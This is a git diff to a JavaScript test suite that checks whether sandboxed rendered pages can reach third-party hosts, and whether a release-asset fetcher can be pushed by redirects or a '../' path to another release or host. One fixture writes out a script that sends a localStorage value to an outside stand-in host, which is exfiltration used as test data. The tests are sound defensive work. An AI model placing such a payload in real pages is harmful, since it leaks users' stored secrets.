@@ -1,7 +1,7 @@
 import {test} from "node:test";
 import assert from "node:assert/strict";
 import {chromium} from "playwright-core";
-import {useRelease} from "./interaction.mjs";
+import {useRelease,fetchReleaseAsset} from "./interaction.mjs";
 
 const slug="fixture-garden",release="a".repeat(40);
 const html='<h1>Garden notes</h1><form><label>Note <input name="note"></label><button>Save</button></form><ul id="notes"></ul><script src="script.js"></script>';
@@ -32,4 +32,14 @@ test("rendered code cannot request third-party URLs or write network data",async
   paths.push([s,r,p]);return p==="index.html"?'<h1>Safe</h1><img src="https://example.com/exfil"><script>fetch("https://example.com/"+localStorage.privateValue).catch(()=>{});fetch("/other-site/index.html").catch(()=>{});</script>':null;
  });
  assert.deepEqual(paths,[[slug,release,"index.html"]]);assert.match(result.text,/Safe/);assert.ok(result.errors.length>0);
+});
+
+test("Worker-compatible manual redirects cannot fetch a different release or host",async t=>{
+ let calls=0;
+ t.mock.method(globalThis,"fetch",async(url,options)=>{
+  calls++;assert.equal(options.redirect,"manual");assert.equal(url,"https://raw.githubusercontent.com/hello-nimo/"+slug+"/"+release+"/index.html");
+  return new Response("",{status:302,headers:{Location:"https://example.com/"}});
+ });
+ assert.equal(await fetchReleaseAsset(slug,release,"index.html"),null);assert.equal(calls,1);
+ assert.equal(await fetchReleaseAsset(slug,release,"../index.html"),null);assert.equal(calls,1);
 });
